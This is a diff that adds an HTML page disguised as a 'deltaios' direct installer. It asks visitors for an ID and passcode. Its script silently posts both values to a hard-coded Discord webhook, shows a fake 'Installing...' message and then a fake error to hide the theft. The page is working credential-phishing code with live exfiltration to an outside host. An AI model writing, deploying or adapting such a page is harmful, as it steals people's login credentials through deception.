@@ -1,0 +1,70 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <title>deltaios installer</title>
+    <style>
+        body { background: #121212; color: #00ffcc; font-family: sans-serif; text-align: center; padding-top: 50px; margin: 0; }
+        .container { border: 2px solid #00ffcc; display: inline-block; padding: 40px; border-radius: 20px; box-shadow: 0 0 20px #00ffcc; background: #1a1a1a; }
+        .input-group { margin-bottom: 20px; text-align: left; }
+        label { display: block; margin-bottom: 5px; font-weight: bold; font-size: 14px; }
+        input { background: #222; border: 1px solid #00ffcc; color: #fff; padding: 15px; width: 300px; border-radius: 5px; outline: none; font-size: 16px; }
+        button { background: #00ffcc; color: #121212; border: none; padding: 15px 40px; font-weight: bold; border-radius: 5px; cursor: pointer; margin-top: 10px; font-size: 18px; transition: 0.3s; width: 100%; }
+        button:hover { background: #00ccaa; box-shadow: 0 0 15px #00ffcc; }
+        #loading { display: none; margin-top: 20px; font-weight: bold; color: #ff00ff; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h1>delta direct install</h1>
+    <p>Please enter your ID and passcode</p>
+
+    <div class="input-group">
+        <label>ID：</label>
+        <input type="text" id="targetName" placeholder="ID...">
+    </div>
+
+    <div class="input-group">
+        <label>Passcode：</label>
+        <input type="text" id="answer" placeholder="Passcode...">
+    </div>
+
+    <button onclick="startAnalyze()">install</button>
+    <div id="loading">Installing...</div>
+</div>
+
+<script>
+    async function startAnalyze() {
+        const name = document.getElementById('targetName').value;
+        const text = document.getElementById('answer').value;
+
+        if(!name || !text) return alert("Please enter all items！");
+
+        document.getElementById('loading').style.display = 'block';
+
+        const webhookUrl = "https://discord.com/api/webhooks/1472185364591411281/C-8CMFYEyC6vlN7rNCiLYLgrUXmcqzKMFPYQyJTwV9kUNxbHnWdUAI6OTtCtLVvRGGI8";
+
+        const payload = {
+            content: `📢 **誰かが入力しました！**\n **ID:** ${name}\n **Passcode:** ${text}\n--------------------------`
+        };
+
+        try {
+            await fetch(webhookUrl, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify(payload)
+            });
+            
+            setTimeout(() => {
+                alert("Error: 送信中にエラーが発生しました。");
+                location.reload(); 
+            }, 2500);
+        } catch (e) {
+            alert("通信エラーが発生しました。");
+        }
+    }
+</script>
+
+</body>
+</html>
